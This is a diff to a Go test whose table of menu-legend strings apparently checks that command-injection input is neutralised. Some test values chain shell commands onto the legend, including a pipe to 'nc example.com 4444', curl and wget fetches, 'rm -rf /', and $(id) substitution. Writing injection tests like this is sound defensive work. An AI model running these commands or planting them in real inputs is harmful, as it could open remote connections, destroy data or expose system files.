@@ -42,7 +42,8 @@ func TestMenuLegendsKeepCommands(t *testing.T) {
 	for name, value := range map[string]string{
 		"assignment command": "x= fish arg", "assignment path": "x= fish /etc/passwd",
 		"attached space": "D= fish, G = milk", "lower key": "d = fish, G = milk",
-		"pipe": "D = fish, G = milk | nc example.com 4444", "semicolon": "D = fish, G = milk; curl http://example.com/",
+		"uppercase option": "D = fish, G = milk\nXorg -foo 5.90",
+		"pipe":             "D = fish, G = milk | nc example.com 4444", "semicolon": "D = fish, G = milk; curl http://example.com/",
 		"background": "D = fish, G = milk && wget http://example.com/a", "or": "D = fish, G = milk || id",
 		"newline nc": "D = fish, G = milk\nnc example.com 4444", "newline rm": "D = fish, G = milk\nrm -rf /",
 		"substitution": "D = fish, G = milk $(id)", "backquote": "D = fish, G = milk `id`",
